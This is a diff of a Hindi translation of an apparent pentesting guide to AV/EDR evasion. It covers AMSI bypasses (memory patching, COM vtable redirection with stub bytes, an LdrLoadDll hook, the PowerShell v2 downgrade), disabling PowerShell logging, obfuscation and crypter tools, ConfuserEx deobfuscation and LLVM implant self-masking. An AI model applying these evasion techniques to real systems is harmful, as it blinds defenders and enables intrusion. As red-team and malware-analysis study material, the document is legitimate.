+यहाँ इस [Github Gist](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db) से लिया गया एक संशोधित AMSI बायपास है।
 
 ```bash
 Try{#Ams1 bypass technic nº 2
@@ -358,28 +358,28 @@ Try{#Ams1 bypass technic nº 2
    }Catch{Throw $_}
 ```
 
-ध्यान रखें कि यह पोस्ट प्रकाशित होने के बाद संभवतः flag हो जाएगी, इसलिए अगर आपकी योजना undetected रहने की है, तो कोई code प्रकाशित न करें।
+ध्यान रखें कि यह पोस्ट प्रकाशित होने के बाद शायद फ़्लैग हो जाएगा, इसलिए अगर आपका लक्ष्य पकड़े बिना रहना है, तो आपको कोई कोड प्रकाशित नहीं करना चाहिए।
 
-**Memory Patching**
+**मेमोरी पैचिंग**
 
-यह technique सबसे पहले [@RastaMouse](https://twitter.com/_RastaMouse/) ने खोजी थी। इसमें amsi.dll में "AmsiScanBuffer" function (जो user द्वारा दिए गए input को scan करने के लिए ज़िम्मेदार है) का address ढूँढ़कर उसे ऐसे instructions से overwrite किया जाता है जो E_INVALIDARG का code लौटाते हैं। इस तरह, वास्तविक scan का result 0 लौटाता है, जिसे clean result माना जाता है।
+इस तकनीक की खोज सबसे पहले [@RastaMouse](https://twitter.com/_RastaMouse/) ने की थी और इसमें amsi.dll में "AmsiScanBuffer" फ़ंक्शन (जो उपयोगकर्ता द्वारा दिए गए इनपुट को स्कैन करने के लिए ज़िम्मेदार है) का पता ढूँढ़ना शामिल है और उसे ऐसे निर्देशों से अधिलेखित करना शामिल है जो E_INVALIDARG का कोड लौटाएँ। इस तरह, वास्तविक स्कैन का परिणाम 0 होगा, जिसे साफ़ परिणाम माना जाता है।
 
 > [!TIP]
-> अधिक विस्तृत explanation के लिए कृपया [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) पढ़ें।
+> अधिक विस्तृत विवरण के लिए [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) पढ़ें।
 
-powershell के साथ AMSI bypass करने के लिए कई अन्य techniques भी इस्तेमाल की जाती हैं। इनके बारे में और जानने के लिए [**यह page**](basic-powershell-for-pentesters/index.html#amsi-bypass) और [**यह repo**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) देखें।
+PowerShell के साथ AMSI को बायपास करने की कई अन्य तकनीकें भी इस्तेमाल की जाती हैं। इनके बारे में अधिक जानने के लिए [**यह पेज**](basic-powershell-for-pentesters/index.html#amsi-bypass) और [**यह रिपॉज़िटरी**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) देखें।
 
-### `AmsiScanBuffer` patching के बजाय AMSI COM scan-pointer redirection
+### <span class="translation-source-anchor" id="amsi-com-scan-pointer-redirection-instead-of-amsiscanbuffer-patching"></span>`AmsiScanBuffer` पैच करने के बजाय AMSI COM स्कैन-पॉइंटर रीडायरेक्शन
 
-एक अन्य process-local bypass, `AmsiScanBuffer` entry point को बिना छुए छोड़ देता है। रिपोर्ट किए गए 64-bit .NET loader में, CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec` से एक AMSI COM object बनाया जाता है; `Marshal.GetIUnknownForObject()` से interface pointer मिलता है, और offset `0x18` पर मौजूद उसका vtable slot scan-call target के रूप में इस्तेमाल होता है। Loader, `Console.Clear()` के native pointer को एक छोटे x64 stub से patch करता है, `VirtualProtect()` के तहत उस vtable entry को stub पर सेट करता है, और फिर page protection को पहले वाली स्थिति में बहाल कर देता है। इसके लिए 64-bit pointer width और अपेक्षित COM layout, दोनों का होना ज़रूरी है; यह किसी भी AMSI interface या build के लिए कोई generic offset नहीं है। इससे पहले देखे गए stages हैं [signed AppDomainManager sidecar loading](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) और [RESX deserialization](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml)।<sup>[[51]](#references)</sup>
+एक अन्य प्रोसेस-लोकल बायपास में `AmsiScanBuffer` का एंट्री पॉइंट अछूता रहता है। रिपोर्ट किए गए 64-बिट .NET लोडर में, CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec` से AMSI COM ऑब्जेक्ट बनाया जाता है; `Marshal.GetIUnknownForObject()` से इंटरफ़ेस पॉइंटर मिलता है, और ऑफ़सेट `0x18` पर उसका vtable स्लॉट स्कैन-कॉल टारगेट के रूप में इस्तेमाल होता है। लोडर `Console.Clear()` के नेटिव पॉइंटर को छोटे x64 स्टब से पैच करता है, `VirtualProtect()` के तहत उस vtable एंट्री को स्टब पर सेट करता है, फिर पेज की मूल सुरक्षा बहाल करता है। इसके लिए 64-बिट पॉइंटर की चौड़ाई और अपेक्षित COM लेआउट—दोनों का होना ज़रूरी है; यह मनमाने AMSI इंटरफ़ेस या बिल्ड के लिए कोई सामान्य ऑफ़सेट नहीं है। पहले देखे गए चरण हैं: [हस्ताक्षरित AppDomainManager साइडकार लोडिंग](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) और [RESX डिसेरियलाइज़ेशन](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml)।<sup>[[51]](#references)</sup>
 
-देखे गए stub bytes हैं `41 C7 00 01 00 00 00 33 C0 C3`: वे `r8` में मौजूद result pointer पर **1** लिखते हैं और `eax` में **0** लौटाते हैं। इसलिए scan result के `AMSI_RESULT_CLEAN` (0) होने का रिपोर्ट किया गया दावा, `S_OK` return value और output enum को एक मान लेता है। दर्ज `AMSI_RESULT` क्रम में, result **1**, `AMSI_RESULT_NOT_DETECTED` है; यह अब भी detection threshold से नीचे है।<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
+देखे गए स्टब बाइट्स `41 C7 00 01 00 00 00 33 C0 C3` हैं: वे परिणाम पॉइंटर `r8` में **1** लिखते हैं और `eax` में **0** लौटाते हैं। इसलिए, स्कैन परिणाम `AMSI_RESULT_CLEAN` (0) होने का रिपोर्ट किया गया दावा, `S_OK` रिटर्न वैल्यू को आउटपुट enum के साथ मिला देता है। दस्तावेज़ में दिए गए `AMSI_RESULT` क्रम के अनुसार, परिणाम **1** का अर्थ `AMSI_RESULT_NOT_DETECTED` है; यह अब भी डिटेक्शन थ्रेशोल्ड से नीचे है।<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
 
-### amsi.dll को load होने से रोककर AMSI block करना (LdrLoadDll hook)
+### <span class="translation-source-anchor" id="blocking-amsi-by-preventing-amsidll-load-ldrloaddll-hook"></span>amsi.dll को लोड होने से रोककर AMSI ब्लॉक करना (LdrLoadDll हुक)
 
-AMSI तभी initialize होता है, जब current process में `amsi.dll` load हो जाता है। एक मज़बूत, language-agnostic bypass यह है कि `ntdll!LdrLoadDll` पर user-mode hook लगाया जाए, जो अनुरोधित module `amsi.dll` होने पर error लौटाता है। नतीजतन, उस process में AMSI कभी load नहीं होता और कोई scan नहीं होता।<sup>[[23]](#references)</sup>
+AMSI केवल तभी शुरू होता है, जब `amsi.dll` मौजूदा प्रोसेस में लोड हो जाती है। एक सुदृढ़, भाषा-निरपेक्ष बायपास यह है कि `ntdll!LdrLoadDll` पर यूज़र-मोड हुक लगाया जाए, जो अनुरोधित मॉड्यूल `amsi.dll` होने पर त्रुटि लौटाए। इसके परिणामस्वरूप, AMSI कभी लोड नहीं होता और उस प्रोसेस के लिए कोई स्कैन नहीं होता।<sup>[[23]](#references)</sup>
 
-Implementation outline (x64 C/C++ pseudocode):
+कार्यान्वयन की रूपरेखा (x64 C/C++ स्यूडोकोड):
 ```c
 #include <windows.h>
 #include <winternl.h>
@@ -405,151 +405,151 @@ void InstallHook(){
     // e.g., Microsoft Detours / MinHook / custom 14‑byte jmp thunk
 }
 ```
-Notes
-- PowerShell, WScript/CScript और custom loaders—सभी में काम करता है (ऐसी किसी भी चीज़ में जो अन्यथा AMSI load करती)।
-- लंबे command-line artefacts से बचने के लिए, scripts को stdin (`PowerShell.exe -NoProfile -NonInteractive -Command -`) के ज़रिए feed करने के साथ इसका उपयोग करें।
-- इसे LOLBins के ज़रिए execute किए गए loaders में इस्तेमाल होते देखा गया है (जैसे, `DllRegisterServer` को call करने वाला `regsvr32`)।
+टिप्पणियाँ
+- यह PowerShell, WScript/CScript और कस्टम लोडर—सभी में काम करता है (यानी, ऐसी कोई भी चीज़ जो अन्यथा AMSI लोड करती)।
+- लंबी कमांड-लाइन के निशान से बचने के लिए स्क्रिप्ट को stdin के ज़रिए भेजने के साथ इसका उपयोग करें (`PowerShell.exe -NoProfile -NonInteractive -Command -`)।
+- इसे LOLBin के ज़रिए चलाए गए लोडरों में इस्तेमाल होते देखा गया है (उदाहरण के लिए, `regsvr32` का `DllRegisterServer` को कॉल करना)।
 
-**[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** tool भी AMSI bypass करने के लिए script generate करता है।
-**[https://amsibypass.com/](https://amsibypass.com/)** tool भी AMSI bypass करने के लिए script generate करता है। यह randomized user-defined function, variables और character expression का उपयोग करके signature से बचता है, और signature से बचने के लिए PowerShell keywords में random character casing लागू करता है।
+टूल **[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** AMSI को बायपास करने के लिए स्क्रिप्ट भी बनाता है।
+टूल **[https://amsibypass.com/](https://amsibypass.com/)** ऐसी स्क्रिप्ट भी बनाता है जो रैंडमाइज़ किए गए उपयोगकर्ता-निर्धारित फ़ंक्शन, वेरिएबल और कैरेक्टर एक्सप्रेशन के ज़रिए सिग्नेचर से बचती है और सिग्नेचर से बचने के लिए PowerShell कीवर्ड में अक्षरों का केस बेतरतीब ढंग से बदलती है।
 
-**पहचाने गए signature को हटाएँ**
+**पहचाने गए सिग्नेचर को हटाएँ**
 
-आप **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** और **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** जैसे tool का उपयोग करके, current process की memory से पहचाने गए AMSI signature को हटा सकते हैं। यह tool AMSI signature के लिए current process की memory को scan करता है और फिर उसे NOP instructions से overwrite कर देता है, जिससे वह प्रभावी रूप से memory से हट जाता है।
+आप वर्तमान प्रक्रिया की मेमोरी से पहचाने गए AMSI सिग्नेचर को हटाने के लिए **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** और **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** जैसे टूल का उपयोग कर सकते हैं। यह टूल वर्तमान प्रक्रिया की मेमोरी में AMSI सिग्नेचर खोजता है और फिर उसे NOP निर्देशों से अधिलेखित कर देता है, जिससे वह प्रभावी रूप से मेमोरी से हट जाता है।
 
-**AMSI का उपयोग करने वाले AV/EDR products**
+**AMSI का उपयोग करने वाले AV/EDR उत्पाद**
 
-आप **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)** में AMSI का उपयोग करने वाले AV/EDR products की सूची पा सकते हैं।
+AMSI का उपयोग करने वाले AV/EDR उत्पादों की सूची **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)** पर मिल सकती है।
 
-**Powershell version 2 का उपयोग करें**
-यदि आप PowerShell version 2 का उपयोग करते हैं, तो AMSI load नहीं होगा, इसलिए आप अपने scripts को AMSI द्वारा scan किए बिना चला सकते हैं। आप यह कर सकते हैं:
+**Powershell संस्करण 2 का उपयोग करें**
+यदि आप PowerShell संस्करण 2 का उपयोग करते हैं, तो AMSI लोड नहीं होगा, इसलिए आप AMSI द्वारा स्कैन किए बिना अपनी स्क्रिप्ट चला सकते हैं। आप यह इस तरह कर सकते हैं:
 
 ```bash
 powershell.exe -version 2
 ```
 
-## PS लॉगिंग
+## <span class="translation-source-anchor" id="ps-logging"></span>PS लॉगिंग
 
-PowerShell लॉगिंग एक ऐसी सुविधा है जो सिस्टम पर चलाए गए सभी PowerShell commands को लॉग करने देती है। यह auditing और troubleshooting के लिए उपयोगी हो सकती है, लेकिन यह **उन attackers के लिए समस्या भी बन सकती है जो detection से बचना चाहते हैं**।
+PowerShell लॉगिंग एक ऐसी सुविधा है, जो सिस्टम पर निष्पादित सभी PowerShell कमांड का लॉग रखने देती है। यह ऑडिट और समस्या निवारण के लिए उपयोगी हो सकती है, लेकिन यह **पता लगाए जाने से बचने की कोशिश करने वाले हमलावरों के लिए समस्या भी बन सकती है**।
 
-PowerShell लॉगिंग को bypass करने के लिए, आप ये techniques इस्तेमाल कर सकते हैं:
+PowerShell लॉगिंग को बायपास करने के लिए, आप निम्न तकनीकों का उपयोग कर सकते हैं:
 
-- **PowerShell Transcription और Module Logging को disable करें**: इस उद्देश्य के लिए [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) जैसे tool का इस्तेमाल कर सकते हैं।
-- **Powershell version 2 का इस्तेमाल करें**: अगर आप PowerShell version 2 का इस्तेमाल करते हैं, तो AMSI load नहीं होगा, इसलिए आप अपने scripts को AMSI द्वारा scan किए बिना चला सकते हैं। ऐसा करने के लिए: `powershell.exe -version 2`
-- **एक unmanaged PowerShell session का इस्तेमाल करें**: `powershell.exe` launch किए बिना PowerShell host करने के लिए [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) का इस्तेमाल करें (यह Cobalt Strike के `powerpick` में इस्तेमाल किया गया तरीका है)। इससे खास तौर पर `powershell.exe` process से जुड़े controls से बचा जा सकता है, लेकिन यह अपने आप AMSI, Script Block Logging या हर दूसरे PowerShell defense को disable नहीं करता; coverage runtime और host implementation पर निर्भर करती है।
+- **PowerShell ट्रांसक्रिप्शन और मॉड्यूल लॉगिंग अक्षम करें**: इस उद्देश्य के लिए आप [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) जैसे टूल का उपयोग कर सकते हैं।
+- **Powershell संस्करण 2 का उपयोग करें**: यदि आप PowerShell संस्करण 2 का उपयोग करते हैं, तो AMSI लोड नहीं होगा, इसलिए आप AMSI द्वारा स्कैन किए बिना अपनी स्क्रिप्ट चला सकते हैं। आप यह कर सकते हैं: `powershell.exe -version 2`
+- **अनमैनेज्ड PowerShell सत्र का उपयोग करें**: `powershell.exe` लॉन्च किए बिना PowerShell होस्ट करने के लिए [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) का उपयोग करें (यह वही तरीका है जिसका उपयोग Cobalt Strike का `powerpick` करता है)। इससे विशेष रूप से `powershell.exe` प्रक्रिया से जुड़े नियंत्रणों से बचा जा सकता है, लेकिन यह अपने-आप AMSI, Script Block Logging या PowerShell के अन्य सभी बचावों को अक्षम नहीं करता; सुरक्षा कवरेज रनटाइम और होस्ट के कार्यान्वयन पर निर्भर करती है।
 
 
-## Obfuscation
+## <span class="translation-source-anchor" id="obfuscation"></span>ऑबफस्केशन
 
 > [!TIP]
-> कई obfuscation techniques में data को encrypt किया जाता है, जिससे binary की entropy बढ़ जाती है और AVs तथा EDRs के लिए उसे detect करना आसान हो जाता है। इस पर सावधानी बरतें और शायद encryption केवल अपने code के उन खास sections पर लागू करें जो sensitive हैं या जिन्हें छिपाने की ज़रूरत है।
+> कई ऑबफस्केशन तकनीकें डेटा को एन्क्रिप्ट करने पर निर्भर करती हैं, जिससे बाइनरी की एंट्रॉपी बढ़ जाती है और AV तथा EDR के लिए उसका पता लगाना आसान हो जाता है। इस मामले में सावधानी बरतें और संभव हो तो एन्क्रिप्शन केवल अपने कोड के उन विशिष्ट हिस्सों पर लागू करें जो संवेदनशील हैं या जिन्हें छिपाने की आवश्यकता है।
 
-### ConfuserEx-Protected .NET Binaries को Deobfuscate करना
+### <span class="translation-source-anchor" id="deobfuscating-confuserex-protected-net-binaries"></span>ConfuserEx-संरक्षित .NET बाइनरी का डीऑबफस्केशन
 
-ConfuserEx 2 (या commercial forks) का इस्तेमाल करने वाले malware का analysis करते समय, protection की कई layers का सामना करना आम है, जो decompilers और sandboxes को रोक देती हैं। नीचे दिया गया workflow भरोसेमंद तरीके से **लगभग original IL को restore करता है**, जिसे बाद में dnSpy या ILSpy जैसे tools में C# में decompile किया जा सकता है।<sup>[[10]](#references)</sup>
+ConfuserEx 2 (या उसके व्यावसायिक फोर्क) का उपयोग करने वाले मैलवेयर का विश्लेषण करते समय, सुरक्षा की कई परतों का सामना करना आम बात है, जो डीकंपाइलर और सैंडबॉक्स को रोकती हैं।  नीचे दिया गया कार्यप्रवाह विश्वसनीय रूप से **लगभग मूल IL को पुनर्स्थापित करता है** , जिसे बाद में dnSpy या ILSpy जैसे टूल में C# में डीकंपाइल किया जा सकता है।<sup>[[10]](#references)</sup>
 
-1.  Anti-tampering हटाना – ConfuserEx हर *method body* को encrypt करता है और उसे *module* static constructor (`<Module>.cctor`) के अंदर decrypt करता है। यह PE checksum को भी patch करता है, ताकि कोई भी modification होने पर binary crash हो जाए। Encrypted metadata tables खोजने, XOR keys recover करने और एक साफ assembly को rewrite करने के लिए **AntiTamperKiller** का इस्तेमाल करें:
+1.  एंटी-टैम्पर हटाना – ConfuserEx हर *मेथड बॉडी* को एन्क्रिप्ट करता है और उसे *मॉड्यूल* के स्टैटिक कंस्ट्रक्टर (`<Module>.cctor`) के भीतर डिक्रिप्ट करता है।  यह PE चेकसम को भी पैच करता है, ताकि कोई भी संशोधन बाइनरी को क्रैश कर दे।  एन्क्रिप्ट की गई मेटाडेटा तालिकाओं का पता लगाने, XOR कुंजियाँ पुनर्प्राप्त करने और साफ़ असेंबली को फिर से लिखने के लिए **AntiTamperKiller** का उपयोग करें:
    ```bash
    # https://github.com/wwh1004/AntiTamperKiller
    python AntiTamperKiller.py Confused.exe Confused.clean.exe
    ```
-   Output में 6 anti-tamper parameters (`key0-key3`, `nameHash`, `internKey`) शामिल हैं, जो अपना unpacker बनाते समय उपयोगी हो सकते हैं।
+   आउटपुट में 6 एंटी-टैम्पर पैरामीटर (`key0-key3`, `nameHash`, `internKey`) शामिल हैं, जो अपना अनपैकर बनाते समय उपयोगी हो सकते हैं।
 
-2.  Symbol / control-flow recovery – *clean* file को **de4dot-cex** (de4dot का ConfuserEx-aware fork) में दें।
+2.  सिंबल / कंट्रोल-फ़्लो पुनर्प्राप्ति – *साफ़* फ़ाइल को **de4dot-cex** (de4dot का ConfuserEx-संगत फोर्क) में दें।
    ```bash
    de4dot-cex -p crx Confused.clean.exe -o Confused.de4dot.exe
    ```
-   Flags:
-     • `-p crx` – ConfuserEx 2 profile चुनें
-     • de4dot control-flow flattening को undo करेगा, original namespaces, classes और variable names को restore करेगा और constant strings को decrypt करेगा।
+   फ़्लैग:
+     • `-p crx` – ConfuserEx 2 प्रोफ़ाइल चुनें
+     • de4dot कंट्रोल-फ़्लो फ़्लैटनिंग को पूर्ववत करेगा, मूल नेमस्पेस, क्लास और वेरिएबल नामों को पुनर्स्थापित करेगा तथा कॉन्स्टेंट स्ट्रिंग को डिक्रिप्ट करेगा।
 
-3.  Proxy-call stripping – ConfuserEx decompilation को और मुश्किल बनाने के लिए direct method calls को lightweight wrappers (जिन्हें *proxy calls* भी कहते हैं) से बदल देता है। इन्हें **ProxyCall-Remover** से हटाएँ:
+3.  प्रॉक्सी-कॉल हटाना – ConfuserEx सीधे मेथड कॉल को हल्के रैपर (जिन्हें *प्रॉक्सी कॉल* भी कहते हैं) से बदल देता है, ताकि डीकंपाइलेशन को और बाधित किया जा सके। इन्हें **ProxyCall-Remover** से हटाएँ:
    ```bash
    ProxyCall-Remover.exe Confused.de4dot.exe Confused.fixed.exe
    ```
-   इस step के बाद आपको opaque wrapper functions (`Class8.smethod_10`, …) के बजाय सामान्य .NET API, जैसे `Convert.FromBase64String` या `AES.Create()`, दिखाई देने चाहिए।
+   इस चरण के बाद आपको अस्पष्ट रैपर फ़ंक्शनों (`Class8.smethod_10`, …) के बजाय सामान्य .NET API, जैसे `Convert.FromBase64String` या `AES.Create()`, दिखाई देने चाहिए।
 
-4.  Manual clean-up – परिणामी binary को dnSpy में चलाएँ और बड़े Base64 blobs या `RijndaelManaged`/`TripleDESCryptoServiceProvider` के उपयोग को खोजें, ताकि *real* payload का पता लगाया जा सके। अक्सर malware इसे `<Module>.byte_0` के अंदर initialized TLV-encoded byte array के रूप में रखता है।
+4.  मैन्युअल सफ़ाई – परिणामी बाइनरी को dnSpy में चलाएँ और बड़े Base64 ब्लॉब या `RijndaelManaged`/`TripleDESCryptoServiceProvider` के उपयोग खोजें, ताकि *असली* पेलोड का पता लगाया जा सके। अक्सर मैलवेयर इसे `<Module>.byte_0` के अंदर आरंभ किए गए TLV-एन्कोडेड बाइट ऐरे के रूप में रखता है।
 
-ऊपर दी गई chain, malicious sample चलाने की आवश्यकता के बिना, execution flow को restore करती है – offline workstation पर काम करते समय यह उपयोगी है।
+ऊपर दी गई श्रृंखला दुर्भावनापूर्ण नमूने को चलाने की ज़रूरत के **बिना** निष्पादन प्रवाह बहाल करती है – ऑफ़लाइन वर्कस्टेशन पर काम करते समय उपयोगी।
 
-> 🛈  ConfuserEx `ConfusedByAttribute` नाम का एक custom attribute बनाता है, जिसका उपयोग samples को अपने आप triage करने के लिए IOC के रूप में किया जा सकता है।
+> 🛈 ConfuserEx `ConfusedByAttribute` नाम का एक कस्टम एट्रिब्यूट बनाता है, जिसका उपयोग नमूनों की स्वचालित प्रारंभिक जाँच के लिए IOC के रूप में किया जा सकता है।
 
-#### One-liner
+#### <span class="translation-source-anchor" id="one-liner"></span>एक-पंक्ति कमांड
 ```bash
 autotok.sh Confused.exe  # wrapper that performs the 3 steps above sequentially
 ```
 
 ---
 
-- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: C# obfuscator**
-- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): इस project का उद्देश्य [LLVM](http://www.llvm.org/) compilation suite का एक open-source fork प्रदान करना है, जो [code obfuscation](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) और tamper-proofing के ज़रिए software security को बेहतर बना सके।
-- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator दिखाता है कि किसी external tool का उपयोग किए बिना और compiler को बदले बिना, compile time पर obfuscated code बनाने के लिए `C++11/14` भाषा का उपयोग कैसे किया जा सकता है।
-- [**obfy**](https://github.com/fritzone/obfy): C++ template metaprogramming framework से तैयार की गई obfuscated operations की एक layer जोड़ें, जिससे application को crack करने की कोशिश करने वाले व्यक्ति का काम थोड़ा मुश्किल हो जाए।
-- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz एक x64 binary obfuscator है, जो कई तरह की PE files को obfuscate कर सकता है, जिनमें .exe, .dll और .sys शामिल हैं।
-- [**metame**](https://github.com/a0rtega/metame): Metame मनमाने executables के लिए एक सरल metamorphic code engine है।
-- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator, ROP (return-oriented programming) का उपयोग करने वाली LLVM-supported भाषाओं के लिए fine-grained code obfuscation framework है। ROPfuscator, सामान्य instructions को ROP chains में बदलकर assembly code स्तर पर program को obfuscate करता है, जिससे सामान्य control flow की हमारी सहज समझ बाधित होती है।
-- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt, Nim में लिखा गया .NET PE Crypter है।
-- [**inceptor**](https://github.com/klezVirus/inceptor)**:** Inceptor मौजूदा EXE/DLL को shellcode में बदलकर उन्हें load कर सकता है।
+- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: C# ऑब्फ़स्केटर**
+- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): इस परियोजना का उद्देश्य [LLVM](http://www.llvm.org/) कंपाइलेशन सूट का एक ओपन-सोर्स फ़ोर्क उपलब्ध कराना है, जो [कोड ऑब्फ़स्केशन](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) और छेड़छाड़-रोध के ज़रिए सॉफ़्टवेयर सुरक्षा को बेहतर बना सके।
+- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator दिखाता है कि किसी बाहरी टूल का उपयोग किए बिना और कंपाइलर में बदलाव किए बिना, कंपाइल-टाइम पर ऑब्फ़स्केटेड कोड बनाने के लिए `C++11/14` भाषा का उपयोग कैसे किया जा सकता है।
+- [**obfy**](https://github.com/fritzone/obfy): C++ टेम्पलेट मेटाप्रोग्रामिंग फ़्रेमवर्क से जनरेट किए गए ऑब्फ़स्केटेड ऑपरेशनों की एक परत जोड़ें, जिससे एप्लिकेशन को क्रैक करने की कोशिश करने वाले व्यक्ति का काम थोड़ा कठिन हो जाएगा।
+- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz एक x64 बाइनरी ऑब्फ़स्केटर है, जो .exe, .dll और .sys सहित कई प्रकार की PE फ़ाइलों को ऑब्फ़स्केट कर सकता है।
+- [**metame**](https://github.com/a0rtega/metame): Metame मनमाने एक्ज़ीक्यूटेबल के लिए एक सरल मेटामॉर्फ़िक कोड इंजन है।
+- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator, ROP (रिटर्न-ओरिएंटेड प्रोग्रामिंग) का उपयोग करके LLVM-समर्थित भाषाओं के लिए एक सूक्ष्म-स्तरीय कोड ऑब्फ़स्केशन फ़्रेमवर्क है। ROPfuscator असेंबली कोड स्तर पर नियमित निर्देशों को ROP चेन में बदलकर प्रोग्राम को ऑब्फ़स्केट करता है, जिससे सामान्य नियंत्रण प्रवाह की हमारी सहज समझ बाधित होती है।
+- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt, Nim में लिखा गया .NET PE क्रिप्टर है।
+- [**inceptor**](https://github.com/klezVirus/inceptor)**:** Inceptor मौजूदा EXE/DLL को शेलकोड में बदलकर लोड कर सकता है।
 
-### LLVM compiler-assisted per-function self-masking
+### <span class="translation-source-anchor" id="llvm-compiler-assisted-per-function-self-masking"></span>LLVM कंपाइलर-सहायता से प्रति-फ़ंक्शन स्व-मास्किंग
 
-पूरे implant को सिर्फ़ उसके सोते समय mask करने के बजाय, संशोधित LLVM X86 backend चुने गए functions को निष्क्रिय रहने पर XOR-mask रख सकता है। Function Peekaboo PoC, `REG_` वाले demangled names चुनता है, अंतिम machine code के चारों ओर position-independent entry/exit stubs inject करता है, और `.text` में एक साझा masking handler emit करता है; source-level signatures और Windows x64 calling convention अपरिवर्तित रहते हैं।<sup>[[38]](#references)[[39]](#references)</sup>
+पूरे इम्प्लांट को केवल उसके निष्क्रिय रहने के दौरान मास्क करने के बजाय, संशोधित LLVM X86 बैकएंड चुने हुए फ़ंक्शनों के निष्क्रिय रहने पर उन्हें XOR-मास्क करके रख सकता है। Function Peekaboo PoC ऐसे डिमैंगल किए गए नाम चुनता है जिनमें `REG_` शामिल हो, अंतिम मशीन कोड के आसपास पोज़िशन-इंडिपेंडेंट एंट्री/एग्ज़िट स्टब जोड़ता है, और `.text` में एक साझा मास्किंग हैंडलर उत्सर्जित करता है; सोर्स-स्तर के सिग्नेचर और Windows x64 कॉलिंग कन्वेंशन अपरिवर्तित रहते हैं।<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Backend control-flow transformation
+#### <span class="translation-source-anchor" id="backend-control-flow-transformation"></span>बैकएंड नियंत्रण-प्रवाह रूपांतरण
 
-यह instruction selection और optimization के बाद होना चाहिए, क्योंकि transformation में **हर emitted return** शामिल होना चाहिए और x86 का सटीक layout पता होना चाहिए। एक pre-emission `MachineFunctionPass`, आख़िरी `MachineInstr::isReturn()` ढूँढ़ता है, उसे हटाता है ताकि अंतिम path appended epilogue में आगे बढ़े, और पहले के returns को `JMP_1 handler` से बदलता है। हर return से पहले compiler द्वारा generate किया गया stack/frame teardown बनाए रखें; केवल return instruction को redirect करें।<sup>[[38]](#references)[[39]](#references)</sup>
+यह निर्देश चयन और ऑप्टिमाइज़ेशन के बाद होना चाहिए, क्योंकि रूपांतरण में **उत्सर्जित हर रिटर्न** शामिल होना चाहिए और x86 का सटीक लेआउट पता होना चाहिए। एक प्री-एमिशन `MachineFunctionPass` आख़िरी `MachineInstr::isReturn()` ढूँढ़ता है, उसे हटाता है ताकि अंतिम पथ जोड़ी गई एपिलॉग में आगे बढ़े, और उससे पहले के रिटर्न को `JMP_1 handler` से बदल देता है। हर रिटर्न से पहले कंपाइलर-जनरेटेड स्टैक/फ़्रेम टियरडाउन को बनाए रखें; केवल रिटर्न निर्देश को रीडायरेक्ट करें।<sup>[[38]](#references)[[39]](#references)</sup>
 
-`X86AsmPrinter::emitFunctionBodyStart()` और `emitFunctionBodyEnd()` per-function stubs emit करते हैं, जबकि `emitEndOfAsmFile()` handler emit करता है। Emission stages के बीच साझा symbols, prologue branch को उसके बाद आने वाले epilogue पर target करने देते हैं; manually emitted near `je` के लिए, `0F 84` के बाद चार-byte MC expression `target - address_after_je` लिखें। Handler के लिए calls और jumps को `MCInst` objects (`CALL64pcrel32` और `JMP_1`) के रूप में emit किया जा सकता है। जब किसी unselected function में कोई बदलाव न किया गया हो, तो pass को `false` लौटाना चाहिए; PoC इस स्थिति में ग़लती से `true` लौटाता है।<sup>[[38]](#references)[[39]](#references)</sup>
